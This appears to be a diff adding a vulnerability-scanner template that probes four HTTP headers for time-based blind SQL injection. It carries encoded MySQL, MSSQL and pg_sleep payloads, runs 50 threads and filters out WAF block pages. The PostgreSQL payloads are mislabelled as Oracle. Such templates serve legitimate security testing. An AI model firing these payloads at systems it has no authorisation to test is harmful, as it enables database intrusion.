@@ -1,0 +1,54 @@
+id: header-based-sqli-time
+
+info:
+  name: Header based sqli (sleep)
+  author: ac1d (Richard Jones ~ DefenceLogic.io)
+  severity: critical
+  description: Header test for blind sleep payloads.
+  reference:
+    - https://github.com/AssassinUKG
+  tags: sqli,blind,header
+
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}"
+    headers:
+      X-Forwarded-For: "{{sqli_payload}}"
+      User-Agent: "{{sqli_payload}}"
+      Referer: "{{sqli_payload}}"
+      X-Real-IP: "{{sqli_payload}}"
+    payloads:
+      sqli_payload:
+        # mysql
+        - (select*from(select(sleep(7)))a)
+        - '%28select%2Afrom%28select%28sleep%287%29%29%29a%29'
+        - "1%20OR%20ELT%28%5B33%5D%3D%5B33%5D%2CSLEEP%28%5B7%5D%29%29"
+        - "1+AND+ELT%281337%3D1337%2CSLEEP%287%29%29"
+        # MSSQL
+        - ;waitfor delay '0:0:7'--
+        - '%3Bwaitfor%20delay%20%270%3A0%3A7%27%2D%2D'
+        # Oracle
+        - 'select 1 from pg_sleep(7)'
+        - '%28select%201%20from%20pg%5Fsleep%287%29%29'
+        - '%7C%7C%28select%201%20from%20pg%5Fsleep%287%29%29'
+
+    attack: clusterbomb
+    threads: 50
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        dsl:
+          - "duration>=7 && duration<=8"
+
+      - type: word
+        words:
+          - "Access Denied"
+          - "Error 1006"
+          - "Cloudflare"
+          - "403 Forbidden"
+        condition: or
+        part: body
+        negative: true
